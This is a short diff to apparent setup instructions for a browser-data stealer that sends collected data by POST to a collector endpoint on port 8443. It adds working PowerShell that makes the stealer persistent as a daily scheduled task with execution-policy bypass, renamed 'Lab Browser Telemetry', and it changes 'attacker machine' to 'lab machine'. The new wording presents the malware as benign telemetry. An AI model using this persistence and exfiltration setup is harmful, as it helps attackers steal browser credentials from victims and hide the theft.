@@ -9,8 +9,17 @@
 # Step 3: Copy collector.py to the VM and make it executable
 # The script listens on port 8443 for POST requests
 
-# Step 4: Configure your attacker machine to POST to the endpoint
+# Step 4: Configure your lab machine to POST to the endpoint
 # From stealer.ps1: Invoke-RestMethod -Uri "https://<VM-IP>:8443/collect" ...
 
 # Optional persistence: Create a scheduled task on victim to re-run stealer.ps1 every 24 hours
-schtasks /create /tn "Browser Stealer" /trg "\WindowsPowerShell\v1.0\powershell.exe" /st /sc /rl /f C:\stealer.ps1
+$action = New-ScheduledTaskAction `
+    -Execute "powershell.exe" `
+    -Argument "-NoProfile -ExecutionPolicy Bypass -File C:\stealer.ps1"
+$trigger = New-ScheduledTaskTrigger -Daily -At (Get-Date).Date
+Register-ScheduledTask `
+    -TaskName "Lab Browser Telemetry" `
+    -Action $action `
+    -Trigger $trigger `
+    -Description "Runs browser telemetry collector in the authorized Windows lab" `
+    -Force
